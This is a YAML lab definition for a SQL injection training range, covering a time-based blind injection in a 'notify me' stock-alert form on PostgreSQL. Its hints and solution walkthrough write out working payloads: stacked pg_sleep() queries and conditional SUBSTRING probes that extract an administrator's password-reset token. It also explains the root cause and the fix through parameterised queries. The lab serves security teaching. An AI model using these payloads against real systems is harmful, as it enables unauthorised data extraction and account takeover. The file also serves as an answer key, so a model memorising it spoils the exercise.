@@ -1,0 +1,86 @@
+# TIM-02 — Back-in-stock alerts
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: TIM-02
+order: 16
+title: Back-in-stock alerts
+category: time
+difficulty: Advanced
+engine: postgres
+optional: false
+cwe:
+- CWE-89
+summary: Extract a secret with conditional pg_sleep() delays.
+scenario: “Notify me when it's back” checks whether you are already subscribed before adding you. The response is
+  the same whatever happens, and database errors are swallowed.
+objective: 'Sign in to the shop as the user <code>administrator</code>. The administrator''s password is random
+  and never shown, but there is a pending password-reset request for that account: its token is stored in the <code>password_resets</code>
+  table (columns <code>user_id</code>, <code>token</code>, <code>expires_at</code>, <code>used_at</code>; the administrator
+  is <code>users.id = 1</code>). Recover the token, open <code>/account/reset-password?token=…</code>, choose a
+  new password and sign in.'
+application:
+  feature: alerts.back_in_stock
+  feature_name: “Notify me when it's back” stock alerts
+  route: POST /products/{id}/notify
+  parameter: email (form field)
+  query_context: String literal in WHERE; the response is always identical
+  verbose_errors: false
+completion:
+  validator: admin_session
+  condition: An authenticated session exists in this lab instance for the administrator account.
+  evidence: The shop's sign-in handler records which account a new session belongs to; a session for administrator
+    in this lab instance completes the lab.
+prerequisites:
+- A tool that records response times (Burp Repeater/Intruder shows them).
+learning_objectives:
+- Use stacked queries in PostgreSQL.
+- Build conditional delays with <code>CASE WHEN … THEN pg_sleep(n)</code>.
+accounts:
+- username: administrator
+  password: unknown — random per reset
+  role: Target account
+  you: false
+hints:
+- Submit the form and capture the request.
+- PostgreSQL accepts a second statement after <code>;</code> here.
+- <code>SELECT CASE WHEN (condition) THEN pg_sleep(3) ELSE pg_sleep(0) END</code>.
+solution:
+  walkthrough:
+  - text: 'Use the <em>Notify me</em> form on a product page and capture the POST. The lookup is roughly:'
+    code: SELECT id FROM stock_alerts WHERE product_id = 1 AND email = '<email>'
+  - text: 'Confirm the delay:'
+    code: email=x'; SELECT pg_sleep(4)--
+  - text: 'Ask one question at a time:'
+    code: email=x'; SELECT CASE WHEN (SUBSTRING((SELECT token FROM password_resets WHERE user_id=1 AND used_at IS
+      NULL LIMIT 1),1,1)='a') THEN pg_sleep(3) ELSE pg_sleep(0) END--
+  - text: Recover all 20 characters, use the token at <code>/account/reset-password?token=…</code> and sign in as
+      <code>administrator</code>. Solved.
+source_to_sink:
+- 'Source: email (form field) — sent to POST /products/{id}/notify.'
+- 'Feature: “Notify me when it''s back” stock alerts.'
+- While this lab runs in vulnerable mode the shop dispatches to alert_exists(); otherwise the parameterised alert_exists()
+  runs.
+- 'Sink: the value is concatenated into the SQL text (String literal in WHERE; the response is always identical)
+  and executed by Database.raw() on PostgreSQL 16, as this lab''s own least-privilege account.'
+- 'Observed: An authenticated session exists in this lab instance for the administrator account.'
+root_cause: The application builds its SQL statement by inserting email directly into the query text, so quotes,
+  comments and keywords in the input change the statement's structure instead of being treated as data. The response
+  is identical whatever happens, so only its duration leaks.
+remediation: 'Keep the SQL text fixed and pass every value as a driver parameter (%s placeholders), as alert_exists()
+  does. Defence in depth: a least-privilege database account per application, statement timeouts and generic error
+  pages.'
+engine_notes: PostgreSQL's <code>pg_sleep()</code> returns <code>void</code>, so it is easiest to call it in its
+  own statement. The shop's driver allows several statements separated by <code>;</code> when no parameters are
+  bound.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the PostgreSQL 16 template,
+    creates a new least-privilege account and writes newly randomised secrets. The instance's generation number
+    goes up, so any shop session still bound to the old instance is signed out. Your progress record (solved before,
+    hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-TIM-02
+  vulnerable: nexamart.storefront.vulnerable.engagement.alert_exists
+  secure: nexamart.storefront.repositories.engagement.alert_exists
+regression_test: tests/test_labs.py::x_tim02
